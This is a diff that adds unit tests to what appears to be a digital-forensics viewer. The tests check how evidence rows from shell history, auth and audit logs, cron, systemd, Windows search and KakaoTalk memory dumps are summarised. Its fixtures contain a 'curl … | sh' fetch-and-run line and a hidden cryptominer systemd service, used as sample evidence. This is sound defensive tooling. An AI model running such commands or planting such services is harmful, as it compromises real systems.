@@ -393,6 +393,20 @@ describe("kind default columns (§4.3) and sort keys", () => {
     expect(cols.get("역할")?.format?.(message)).toBe("사용자");
     expect(cols.get("역할")?.tooltip?.(message)).toBe("원래 값: user");
     expect(cols.get("모델")?.format?.(message)).toBe("claude-opus-4");
+    // Every kind in AI_AGENT_LABELS writes the same row shape, so every one gets these columns.
+    for (const kind of [
+      "codex-cli",
+      "gemini-cli",
+      "omp-pi",
+      "editor-chat",
+      "agent-mcp",
+      "cataly-hub",
+      "dori-state",
+    ]) {
+      const headers = artifactColumnsForKind(kind).map((c) => c.header);
+      expect(headers).toContain("본문");
+      expect(headers).toContain("역할");
+    }
 
     const call = agentRow(
       { timestamp_utc: "2026-11-20T04:05:07+00:00", tool_name: "Bash", command_line: "rg -n needle src" },
@@ -434,6 +448,133 @@ describe("summary rules (§4.3)", () => {
     expect(
       summarizeArtifact("agent-parse-note", { reason: "source-unreadable" }, "C:/p/5f.jsonl").title,
     ).toBe("source-unreadable");
+  });
+  it("one file, many rows: the 항목 column tells them apart instead of repeating the file name", () => {
+    // .bash_history: thousands of rows out of one file, every one of them titled `.bash_history`.
+    const history = (command: string) =>
+      summarizeArtifact(
+        "linux-shell-history",
+        { command, user: "dori", shell_history: ".bash_history" },
+        "/home/dori/.bash_history",
+      );
+    expect(history("curl http://a/b.sh | sh").title).toBe("curl http://a/b.sh | sh");
+    expect(history("ssh root@10.0.0.9").title).toBe("ssh root@10.0.0.9");
+    expect(history("ls").detail).toBe("dori · .bash_history");
+    // auth.log / audit.log lines.
+    expect(
+      summarizeArtifact(
+        "linux-auth-log-event",
+        { message: "Failed password for root from 10.0.0.9", process_hint: "sshd" },
+        "/var/log/auth.log",
+      ),
+    ).toEqual({ title: "Failed password for root from 10.0.0.9", detail: "sshd" });
+    expect(
+      summarizeArtifact(
+        "linux-auditd-event",
+        { type: "EXECVE", exe: "/usr/bin/nc" },
+        "/var/log/audit/audit.log",
+      ).title,
+    ).toBe("EXECVE");
+    // knowledgeC.db: one database, one row per interval.
+    expect(
+      summarizeArtifact(
+        "macos-knowledgec-event",
+        { stream: "/app/inFocus", bundle_id: "com.apple.Safari", owner: "dori" },
+        "/Users/dori/.../knowledgeC.db",
+      ),
+    ).toEqual({ title: "/app/inFocus com.apple.Safari", detail: "dori" });
+    // Windows.edb carved candidates.
+    expect(
+      summarizeArtifact(
+        "windows-search-edb-pivot",
+        { candidate_value: "C:/Users/a/secret.docx", candidate_kind: "item-path" },
+        "C:/.../Windows.edb",
+      ),
+    ).toEqual({ title: "C:/Users/a/secret.docx", detail: "item-path" });
+    expect(
+      summarizeArtifact(
+        "windows-search-edb-page-candidate",
+        { page_index: 42, url_candidates: ["https://example.test/x"] },
+        "C:/.../Windows.edb",
+      ),
+    ).toEqual({ title: "https://example.test/x", detail: "페이지 42" });
+    // KakaoTalk memory residue.
+    expect(
+      summarizeArtifact(
+        "kakaotalk-memory-message-residue",
+        { message: "거기서 보자", author_id: "7788", chat_id: "11" },
+        "/case/dump.raw",
+      ),
+    ).toEqual({ title: "거기서 보자", detail: "7788 · 11" });
+  });
+  it("cron: the run-as user, not the crontab file name the producer puts in owner", () => {
+    // /etc/cron.d/backup → owner "backup" (file name), user "root" (run-as field).
+    expect(
+      summarizeArtifact(
+        "linux-cron-entry",
+        { command: "/opt/x/backup.sh", owner: "backup", user: "root", schedule: "*/5 * * * *" },
+        "/etc/cron.d/backup",
+      ),
+    ).toEqual({ title: "/opt/x/backup.sh", detail: "root · */5 * * * *" });
+    // /var/spool/cron/crontabs/<user>: no user field, the file name is the account.
+    expect(
+      summarizeArtifact(
+        "linux-cron-entry",
+        { command: "/home/dori/x.sh", owner: "dori", user: "", schedule: "@reboot" },
+        "/var/spool/cron/crontabs/dori",
+      ).detail,
+    ).toBe("dori · @reboot");
+  });
+  it('systemd: exec_start is a list — the command, never `["…"]` or `[]`', () => {
+    expect(
+      summarizeArtifact(
+        "linux-systemd-service",
+        { unit_name: "x.service", exec_start: ["/tmp/.x/miner --pool evil"], description: "X" },
+        "/x",
+      ),
+    ).toEqual({ title: "x.service", detail: "/tmp/.x/miner --pool evil" });
+    expect(
+      summarizeArtifact(
+        "linux-systemd-service",
+        { unit_name: "y.service", exec_start: [], description: "Y helper" },
+        "/y",
+      ).detail,
+    ).toBe("Y helper");
+  });
+  it("kakaotalk-memory-*: a Korean label, never the internal token (`dump-skipped`); file name as detail", () => {
+    expect(
+      summarizeArtifact(
+        "kakaotalk-memory-dump-skipped",
+        { display_label: "다른 프로세스 덤프(카카오톡 분석 제외)", skip_reason: "other-process-dump" },
+        "/case/lsass.dmp",
+      ),
+    ).toEqual({ title: "다른 프로세스 덤프(카카오톡 분석 제외)", detail: "lsass.dmp" });
+    expect(
+      summarizeArtifact(
+        "kakaotalk-memory-dump",
+        { display_label: "카카오톡 프로세스 메모리 덤프", analysis_mode: "whole-file" },
+        "/case/KakaoTalk.dmp",
+      ),
+    ).toEqual({ title: "카카오톡 프로세스 메모리 덤프", detail: "KakaoTalk.dmp" });
+    expect(
+      summarizeArtifact("kakaotalk-memory-dump-skipped", { skip_reason: "x" }, "/case/a.dmp").title,
+    ).toBe("카카오톡 메모리 덤프(건너뜀)");
+    expect(summarizeArtifact("kakaotalk-memory-key-residue", { byte_length: 32 }, "/case/k.dmp")).toEqual({
+      title: "카카오톡 메모리 키 잔존",
+      detail: "k.dmp",
+    });
+    expect(
+      summarizeArtifact("kakaotalk-memory-sqlite-carve", { sqlite_status: "header-ok" }, "/case/k.dmp"),
+    ).toEqual({ title: "카카오톡 메모리 SQLite 카빙", detail: "header-ok · k.dmp" });
+    expect(
+      summarizeArtifact("kakaotalk-memory-residue-source", { status: "read" }, "/case/hiberfil.sys").title,
+    ).toBe("카카오톡 메모리 잔존 출처");
+    expect(summarizeArtifact("kakaotalk-memory-analysis-summary", { memory_carve: {} }, "").title).toBe(
+      "카카오톡 메모리 분석 요약",
+    );
+    expect(summarizeArtifact("kakaotalk-memory-new-kind", {}, "/case/z.dmp").title).toBe(
+      "카카오톡 메모리 분석 행",
+    );
   });
   it("windows-sam-*: account candidate · RID", () => {
     expect(
